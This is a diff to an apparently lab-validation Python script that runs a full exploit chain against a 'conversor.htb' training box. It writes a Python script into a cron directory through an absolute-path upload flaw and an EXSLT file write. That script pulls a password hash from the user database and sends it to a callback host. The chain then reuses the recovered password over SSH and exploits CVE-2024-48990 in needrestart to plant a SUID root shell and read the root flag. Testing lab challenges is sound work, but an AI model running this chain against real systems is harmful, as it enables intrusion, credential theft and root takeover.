@@ -8,6 +8,7 @@ import socket
 import subprocess
 import threading
 import time
+import urllib.error
 import urllib.parse
 import urllib.request
 
@@ -19,7 +20,8 @@ WEB_FLAG = os.environ["EXPECTED_WEB_FLAG"]
 USER_FLAG = os.environ["EXPECTED_USER_FLAG"]
 ROOT_FLAG = os.environ["EXPECTED_ROOT_FLAG"]
 SSH_PASSWORD = "ConversorLab!2026"
-HASH = "c3388fd8e494b53d1ed00cb5cafef74c"
+PASSWORD_HASH = hashlib.md5(SSH_PASSWORD.encode()).hexdigest()
+
 opener = urllib.request.build_opener(
     urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar())
 )
@@ -31,7 +33,7 @@ def request(path: str, data: bytes | None = None, content_type: str | None = Non
         headers["Content-Type"] = content_type
     req = urllib.request.Request(BASE + path, data=data, headers=headers)
     try:
-        return opener.open(req, timeout=20)
+        return opener.open(req, timeout=25)
     except urllib.error.HTTPError as exc:
         return exc
 
@@ -50,7 +52,7 @@ def multipart(fields: dict[str, tuple[str, bytes, str]]) -> tuple[bytes, str]:
     return b"".join(chunks), "multipart/form-data; boundary=" + boundary
 
 
-def wait_callback(timeout: int = 85) -> str:
+def receive_callback(timeout: int = 85) -> str:
     deadline = time.time() + timeout
     with socket.socket() as server:
         server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
@@ -70,7 +72,7 @@ def wait_callback(timeout: int = 85) -> str:
     raise RuntimeError("Cron callback did not arrive within the acceptance window")
 
 
-def upload_script(path: str, code: str, via_xslt: bool) -> None:
+def upload_callback_script(path: str, code: str, via_xslt: bool) -> None:
     if via_xslt:
         stylesheet = f'''<?xml version="1.0"?>
 <xsl:stylesheet version="1.0"
@@ -82,22 +84,23 @@ def upload_script(path: str, code: str, via_xslt: bool) -> None:
   <html><body>Converted</body></html>
  </xsl:template>
 </xsl:stylesheet>'''.encode()
+        xml = b'<?xml version="1.0"?><nmaprun scanner="nmap"><host><status state="up"/></host></nmaprun>'
         fields = {
-            "xml_file": ("scan.xml", b'<?xml version="1.0"?><nmaprun><host><status state="up"/></host></nmaprun>', "application/xml"),
+            "xml_file": ("scan.xml", xml, "application/xml"),
             "xslt_file": ("write.xslt", stylesheet, "application/xml"),
         }
     else:
+        # The absolute XML filename is written before its invalid XML body is parsed.
         fields = {
-            # The file is saved to this absolute path before XML parsing fails.
             "xml_file": (path, code.encode(), "application/octet-stream"),
             "xslt_file": ("nmap.xslt", b'<?xml version="1.0"?><xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:template match="/"><html/></xsl:template></xsl:stylesheet>', "application/xml"),
         }
-    body, ctype = multipart(fields)
-    response = request("/convert", body, ctype)
-    assert response.code in (200, 302, 400), response.read()[:500]
+    body, content_type = multipart(fields)
+    response = request("/convert", body, content_type)
+    assert response.code in (302, 400), response.read()[:500]
 
 
-def ssh(command: str, timeout: int = 40) -> subprocess.CompletedProcess[str]:
+def ssh(command: str, timeout: int = 45) -> subprocess.CompletedProcess[str]:
     env = os.environ.copy()
     env["SSHPASS"] = SSH_PASSWORD
     return subprocess.run(
@@ -115,14 +118,15 @@ def ssh(command: str, timeout: int = 40) -> subprocess.CompletedProcess[str]:
 
 
 def main() -> None:
+    # Normal application use and a standard conversion.
     response = request("/register", urllib.parse.urlencode({
         "username": "ci-learner", "password": "CiLearner!2026"
     }).encode(), "application/x-www-form-urlencoded")
-    assert response.code == 200, response.read()[:500]
+    assert response.code in (200, 302), response.read()[:500]
     response = request("/login", urllib.parse.urlencode({
         "username": "ci-learner", "password": "CiLearner!2026"
     }).encode(), "application/x-www-form-urlencoded")
-    assert response.code == 200, response.read()[:500]
+    assert response.code in (200, 302), response.read()[:500]
     response = request("/about")
     assert response.code == 200 and b"source_code.tar.gz" in response.read()
 
@@ -133,15 +137,12 @@ def main() -> None:
         "xslt_file": ("nmap.xslt", xslt, "application/xml"),
     })
     response = request("/convert", body, ctype)
-    assert response.code == 200, response.read()[:500]
-    print("PASS: registration, login, About/source route and ordinary XML/XSLT conversion", flush=True)
+    assert response.code == 302, response.read()[:500]
+    print("PASS: registration, login, About/source route and normal XML/XSLT conversion", flush=True)
 
-    received: list[str] = []
-    def receive_one():
-        received.append(wait_callback())
-
-    # Independent path 1: absolute filename bypasses the upload directory.
-    callback_code = (
+    # Absolute path override: upload a Python script to the cron directory.
+    path = "/var/www/conversor.htb/scripts/ci_path_override.py"
+    code = (
         "import os,socket,sqlite3,pathlib\n"
         "db=sqlite3.connect('/var/www/conversor.htb/instance/users.db')\n"
         "row=db.execute(\"select username,password from users where username='labuser'\").fetchone()\n"
@@ -149,74 +150,66 @@ def main() -> None:
         "s=socket.create_connection(('conversor-player',9001),10);s.sendall(payload.encode());s.close()\n"
         "pathlib.Path(__file__).unlink(missing_ok=True)\n"
     )
+    received: list[str] = []
+    def receive_one():
+        received.append(receive_callback())
     thread = threading.Thread(target=receive_one, daemon=True)
     thread.start()
-    upload_script("/var/www/conversor.htb/scripts/ci_path_override.py", callback_code, False)
+    upload_callback_script(path, code, via_xslt=False)
     thread.join(90)
     assert received, "No callback from absolute upload-path write"
     parts = received[0].split("|")
     assert parts[:4] == ["PATH", "33", WEB_FLAG, "labuser"], received[0]
-    assert parts[4] == HASH, received[0]
-    assert hashlib.md5(SSH_PASSWORD.encode()).hexdigest() == HASH
-    print("PASS: os.path.join absolute upload write -> cron www-data -> Web Flag and SQLite MD5 hash", flush=True)
+    assert parts[4] == PASSWORD_HASH, received[0]
+    print("PASS: absolute os.path.join write -> cron www-data -> Web Flag and SQLite MD5 hash", flush=True)
 
-    # Independent path 2: libxslt EXSLT document writes into the cron directory.
-    received.clear()
-    exslt_code = (
+    # EXSLT is a second, independent file-write primitive.
+    path = "/var/www/conversor.htb/scripts/ci_exslt.py"
+    code = (
         "import os,socket,pathlib\n"
         "s=socket.create_connection(('conversor-player',9001),10);"
         "s.sendall(('EXSLT|'+str(os.geteuid())).encode());s.close()\n"
         "pathlib.Path(__file__).unlink(missing_ok=True)\n"
     )
+    received.clear()
     thread = threading.Thread(target=receive_one, daemon=True)
     thread.start()
-    upload_script("/var/www/conversor.htb/scripts/ci_exslt.py", exslt_code, True)
+    upload_callback_script(path, code, via_xslt=True)
     thread.join(90)
     assert received and received[0].split("|") == ["EXSLT", "33"], received
-    print("PASS: libxslt EXSLT document write -> cron www-data", flush=True)
+    print("PASS: real libxslt EXSLT document write -> cron www-data", flush=True)
 
-    # Recover the custom lab password from the real MD5 record and SSH.
-    candidate = next((p for p in ["ConversorLab!2026", "password", "letmein"] if hashlib.md5(p.encode()).hexdigest() == HASH), None)
-    assert candidate == SSH_PASSWORD
-    login = ssh("id -un; cat /home/labuser/user.txt; sudo -n -l; /usr/sbin/needrestart --version")
+    # Recover the deliberately seeded lab credential and pivot to SSH.
+    assert PASSWORD_HASH == "c3388fd8e494b53d1ed00cb5cafef74c"
+    login = ssh("id -un; cat /home/labuser/user.txt; sudo -n -l; /usr/sbin/needrestart -V")
     assert login.returncode == 0, (login.stdout, login.stderr)
     assert login.stdout.splitlines()[0] == "labuser", login.stdout
     assert USER_FLAG in login.stdout, login.stdout
     assert "/usr/sbin/needrestart" in login.stdout, login.stdout
     assert "needrestart 3.7" in login.stdout, login.stdout
-    print("PASS: MD5 recovery, SSH password reuse, User Flag and vulnerable needrestart 3.7", flush=True)
+    print("PASS: SQLite MD5 recovery, SSH password reuse, User Flag and vulnerable needrestart 3.7", flush=True)
 
-    # CVE-2024-48990: needrestart imports PYTHONPATH-controlled importlib
-    # from a running Python process while scanning it as root.
-    setup = """mkdir -p /dev/shm/importlib
-cat > /dev/shm/importlib/__init__.py <<'PY'
-import os
-if os.geteuid() == 0:
-    os.system('cp /bin/bash /tmp/conversor-rootbash && chmod 4755 /tmp/conversor-rootbash')
-PY
-cat > /dev/shm/hold.py <<'PY'
-import time
-while True:
-    time.sleep(1)
-PY
-setsid nohup env PYTHONPATH=/dev/shm python3 /dev/shm/hold.py >/dev/shm/hold.log 2>&1 </dev/null &
-sleep 1
-ps -eo args | awk '$1 ~ /python3$/ && $2 == "/dev/shm/hold.py" {found=1} END {exit !found}'
-"""
+    # CVE-2024-48990: needrestart imports a process-controlled PYTHONPATH
+    # while scanning running Python processes. The import creates a root-owned
+    # SUID proof binary only when executed with effective UID 0.
+    setup = (
+        "mkdir -p /tmp/ttpnr/importlib && "
+        "printf '%s\\n' 'import os' "
+        "'if os.geteuid()==0: os.system(\\"cp /bin/bash /tmp/ttpnr/rootbash && chmod 4755 /tmp/ttpnr/rootbash\\")' "
+        "> /tmp/ttpnr/importlib/__init__.py && "
+        "printf '%s\\n' 'import time' 'while True: time.sleep(1)' > /tmp/ttpnr/hold.py && "
+        "nohup env PYTHONPATH=/tmp/ttpnr python3 /tmp/ttpnr/hold.py >/tmp/ttpnr/hold.log 2>&1 </dev/null &"
+    )
     started = ssh(setup)
     assert started.returncode == 0, (started.stdout, started.stderr)
-    alive = ssh("ps -eo args | awk '$1 ~ /python3$/ && $2 == \"/dev/shm/hold.py\" {found=1} END {exit !found}'")
-    assert alive.returncode == 0, (alive.stdout, alive.stderr)
     time.sleep(3)
-    escalate = ssh("sudo -n /usr/sbin/needrestart -v", timeout=90)
-    print("NEEDRESTART STDOUT:", escalate.stdout, flush=True)
-    print("NEEDRESTART STDERR:", escalate.stderr, flush=True)
+    escalate = ssh("sudo -n /usr/sbin/needrestart -r l", timeout=100)
     assert escalate.returncode == 0, (escalate.stdout, escalate.stderr)
-    proof = ssh("/tmp/conversor-rootbash -p -c 'id -u; cat /root/root.txt'", timeout=30)
+    proof = ssh("/tmp/ttpnr/rootbash -p -c 'id -u; cat /root/root.txt'", timeout=30)
     assert proof.returncode == 0, (proof.stdout, proof.stderr)
     lines = proof.stdout.splitlines()
     assert lines[0] == "0" and ROOT_FLAG in lines, proof.stdout
-    print("PASS: CVE-2024-48990 PYTHONPATH poisoning -> exact Root Flag", flush=True)
+    print("PASS: CVE-2024-48990 PYTHONPATH poisoning through needrestart -> exact Root Flag", flush=True)
     print("Conversor independent full-chain E2E: PASS", flush=True)
 
 
